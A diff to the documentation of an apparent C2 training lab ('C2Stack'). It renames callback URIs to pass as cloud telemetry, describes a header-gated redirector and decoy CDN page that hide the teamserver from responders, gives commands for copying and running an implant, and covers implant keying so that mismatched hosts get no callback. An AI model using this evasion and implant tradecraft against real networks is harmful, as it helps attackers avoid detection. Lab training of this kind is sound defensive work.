@@ -115,8 +115,8 @@ Styled in C2Stack's signature **Warm Obsidian-Amber** palette (mirroring the log
 │         Header = "cadre-c2"                               Missing / Scanners                     │
 │                   ▼                                               ▼                              │
 │       🟢 [ ROUTED TO C2 CORE ]                           🛡️ [ CLOUDEDGE DECOY CDN ]              │
-│       • URI: `/meridian/beacon` ➔ Meridian :8080         • Serves HTTP 200 Benign CDN HTML       │
-│       • URI: `/sliver/session`  ➔ Sliver :80             • Blue Team / Scanners see NO C2!       │
+│       • URI: `/gateway/v1/telemetry` ➔ Meridian :8080    • Serves HTTP 200 on `/` (404 decoy elsewhere)│
+│       • URI: `/cloud/storage/objects` ➔ Sliver :80      • Blue Team / Scanners see NO C2!       │
 │                                                                                                  │
 │  [2. MERIDIAN DNS TXT COVERT TUNNEL DISSECTOR (Educational Telemetry)]                           │
 │  [15353/UDP] IN:  `01.A3F99B.c2.lab.local`  ➔ Length: 36 bytes (Base32 Chunk 1/2)             │
@@ -142,7 +142,7 @@ Styled in C2Stack's signature **Warm Obsidian-Amber** palette (mirroring the log
 - **The Concept**: Why can't defenders easily find your C2 server by port-scanning your IP address?
 - **How to Practice in the UI**:
   1. Click **`🔴 Threat Hunter / Shodan (No Header)`** $\rightarrow$ Click **Inspect Flow**.
-     - *Observation*: Watch the red divert line fire. The Apache rewrite engine notices the missing `X-Request-ID` header and serves the **CloudEdge CDN Decoy Page** (HTTP 200) for this request. This probe does not establish that separately published control ports or other paths are hidden.
+     - *Observation*: Watch the red divert line fire. The Apache rewrite engine notices the missing `X-Request-ID` header and serves the **CloudEdge CDN Decoy Page** (HTTP 200 on `/`; HTTP 404 decoy on other paths) for this request. This probe does not establish that separately published control ports or other paths are hidden.
   2. Click **`🟢 Victim Callback (Valid Header)`** $\rightarrow$ Click **Inspect Flow**.
      - *Observation*: Watch the green route line trigger. The configured header value matches the redirector rule, and this request is proxied to the selected framework service over Docker networking (e.g., `http://meridian:8080/gateway/v1/telemetry`). The header is a routing condition, not operator or agent authentication.
   3. Click **`🟡 Valid Header (Unknown URI)`**.
@@ -475,8 +475,10 @@ and verify each artifact plus its callback behavior.
 3. **Keying behavior**: a matching host calls back and tasks normally; a
    mismatched host exits silently with zero callbacks. Domain keying compares
    `Environment.UserDomainName` (NETBIOS, not FQDN). Registry keying is
-   **broken upstream** — any real path fails the build (`Config.cs: CS1009`,
-   the builder never escapes build-param backslashes).
+   supported in C2Stack because the repo ships a patched
+   `Docker/mythic/apollo/builder.py` (bind-mounted in compose) that fixes the
+   upstream `Config.cs: CS1009` backslash-escaping failure; see
+   `Docker/mythic/apollo/README.md`.
 4. **Read task output from the `response` table**, not `task.stdout` (which
    only ever holds the creation-time notice in this stack). The portal does
    this for you: `/api/ops/task` returns inline `output`.
@@ -521,7 +523,7 @@ When C2Stack is used against the CADRE range, it generates realistic blue-team t
 
 ---
 
-## 8. End-to-End CADRE Lab Walkthrough (Beginner's First C2 Engagement)
+## 7. End-to-End CADRE Lab Walkthrough (Beginner's First C2 Engagement)
 
 If you have never operated a Command and Control (C2) framework before, this section walks you through your very first live adversary simulation against your **lab environment** (`192.168.100.0/24`).
 
@@ -545,7 +547,7 @@ The victim host calls **outbound** to your C2 redirector over allowed egress pro
 - **Implant / Beacon**: The lightweight executable running on the target endpoint (`parallax-windows-amd64.exe` or Sliver's `beacon.exe`).
 - **Sleep & Jitter**: Implants do not hold an open, continuous connection (which would be instantly flagged by network anomaly detection). Instead, they sleep for a configurable interval (e.g. 5 seconds $\pm$ 20% random jitter) between check-ins to ask: *"Do you have any tasks for me?"*
 - **Asynchronous Tasking**: When you type a command in C2, it does not execute instantaneously like a Bash shell. It queues as a **Task**. On the implant's next check-in, it downloads the task, runs it locally, and uploads the encrypted **Result** on the subsequent check-in.
-- **The Secret Handshake**: The Apache Redirector requires incoming HTTP requests to contain the header `X-Request-ID: cadre-c2`. If an incident responder, security researcher, or network scanner browses to the C2 IP without this header, Apache diverts them to the benign **CloudEdge CDN Decoy Page** (HTTP 200). Your teamserver remains invisible.
+- **The Secret Handshake**: The Apache Redirector requires incoming HTTP requests to contain the header `X-Request-ID: cadre-c2`. If an incident responder, security researcher, or network scanner browses to the C2 IP without this header, Apache diverts them to the benign **CloudEdge CDN Decoy Page** (HTTP 200 on `/`; HTTP 404 decoy on other paths). Your teamserver remains invisible.
 
 ---
 
@@ -589,7 +591,7 @@ Before dropping any executable, verify how the target machine perceives your C2 
    ```cmd
    curl.exe -i http://192.168.100.1/
    ```
-   - *Observation*: Notice the server returns `HTTP/1.1 200 OK` serving the **CloudEdge CDN Global Edge Cache** decoy page! If an analyst investigates the IP, they see only a harmless CDN.
+   - *Observation*: Notice the server returns `HTTP/1.1 200 OK` serving the **CloudEdge CDN Global Edge Cache** decoy page on `/` (other unknown paths return the 404 decoy)! If an analyst investigates the IP, they see only a harmless CDN.
 3. **Test 2 — Header-Matching Callback Route (With C2 Header)**:
    ```cmd
    curl.exe -i -H "X-Request-ID: cadre-c2" http://192.168.100.1/gateway/v1/telemetry/
@@ -603,7 +605,7 @@ The Meridian container automatically builds static binaries on container startup
 
 1. In a PowerShell window on your host, copy the precompiled Windows binary from the container to your host:
    ```powershell
-   docker cp docker-meridian-1:/opt/meridian/payloads/parallax-windows-amd64.exe .
+   docker cp c2stack-meridian-1:/opt/meridian/payloads/parallax-windows-amd64.exe .
    ```
 2. Transfer the executable to `win-target` via SCP:
    ```powershell
@@ -639,7 +641,7 @@ start /b parallax-windows-amd64.exe
    - Shows **Session ID**, Engine **Meridian**, Host **win-target**, User **analyst**, and Transport **HTTP (Proxy)** with live heartbeat pulses.
 2. Open a separate terminal on your host to interact with the Meridian console:
    ```powershell
-   docker exec -it docker-meridian-1 python3 -m meridian.cli
+   docker exec -it c2stack-meridian-1 python3 -m meridian.cli
    ```
 3. List active sessions:
    ```text
@@ -717,7 +719,7 @@ Congratulations! You have completed a full, real-world C2 lifecycle: fronted ing
 
 ---
 
-## 9. Summary Checklist for Operators
+## 8. Summary Checklist for Operators
 
 - [ ] **Docker Host Verified**: Docker Desktop running, `.env` file created and customized.
 - [ ] **Portal Active**: Flight Control UI running at `http://localhost:8000` with all service cards green.
